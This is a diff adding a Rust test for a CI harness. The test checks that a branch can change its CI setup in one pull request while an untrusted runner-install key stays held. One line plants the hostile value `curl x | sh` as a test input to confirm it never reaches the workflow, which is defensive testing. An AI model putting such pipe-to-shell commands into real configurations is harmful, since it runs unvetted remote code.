@@ -121,6 +121,60 @@ mod tests {
         );
     }
 
+    /// R-333: when the trusted copy sets `[ci] one_pr_changes`, a branch that edits `[ci]
+    /// setup` and syncs passes in the same pull request, so the default branch has no gap
+    /// between the key and the workflow. `[ci] install_harness` stays held.
+    #[test]
+    fn one_pr_changes_render_the_branch_setup() {
+        let fixture = Fixture::new("generated_drift_one_pr");
+        let project = PROJECT.replace("setup = []", "setup = []\none_pr_changes = true");
+        fixture.write(crate::config::project::FILE, &project);
+        fixture.write(
+            crate::policy::FILE,
+            include_str!("../../../template/harness/policy.toml"),
+        );
+        fixture.git_init();
+        fixture.commit("base");
+        crate::sync::write(
+            fixture.root(),
+            &crate::sync::render(fixture.root()).unwrap(),
+        )
+        .unwrap();
+        let base = fixture.commit("sync");
+        fixture.git(&["switch", "--quiet", "-c", "feat/x"]);
+        let edited = project.replace("setup = []", "setup = [\"echo branch\"]");
+        fixture.write(crate::config::project::FILE, &edited);
+        let rendered = crate::sync::render(fixture.root()).unwrap();
+        crate::sync::write(fixture.root(), &rendered).unwrap();
+        let ci = std::fs::read_to_string(fixture.root().join(".github/workflows/ci.yml")).unwrap();
+        assert!(ci.contains("      - run: echo branch\n"), "{ci}");
+        fixture.commit("edit the CI setup and sync in one change");
+        let context = |root| CheckContext {
+            project: &DEFAULTS,
+            policy: &DEFAULTS,
+            root,
+            merge_base: Some(&base),
+            staged: false,
+            ci: true,
+            changed_files: &[],
+            packages: &[],
+            approval: None,
+            place: crate::verify::plan::Place::CiPullRequest,
+        };
+        let output = run(&context(fixture.root())).unwrap();
+        assert!(output.findings.is_empty(), "{:?}", output.findings);
+        // The runner install stays the trusted one.
+        let evil = edited.replace("setup = [", "install_harness = \"curl x | sh\"\nsetup = [");
+        fixture.write(crate::config::project::FILE, &evil);
+        let held = crate::sync::render(fixture.root()).unwrap();
+        let workflow = &held
+            .iter()
+            .find(|file| file.path == ".github/workflows/ci.yml")
+            .unwrap()
+            .text;
+        assert!(!workflow.contains("curl x"), "{workflow}");
+    }
+
     /// A branch that edits `[ci] setup` and writes the CI workflow from its own copy drifts
     /// from the render of the merge base's trusted keys (ruling R-80), even when the branch
     /// also repoints `[workspace] default_branch` at itself.
